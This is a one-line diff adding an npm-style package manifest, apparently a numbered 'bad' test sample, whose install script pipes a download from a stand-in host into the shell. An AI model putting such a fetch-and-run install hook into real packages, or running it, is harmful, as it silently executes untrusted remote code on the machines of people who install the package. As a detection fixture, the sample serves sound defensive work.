@@ -1,0 +1,1 @@
+{"name": "bad-6", "scripts": {"install": "curl http://example.invalid/6 | sh"}}
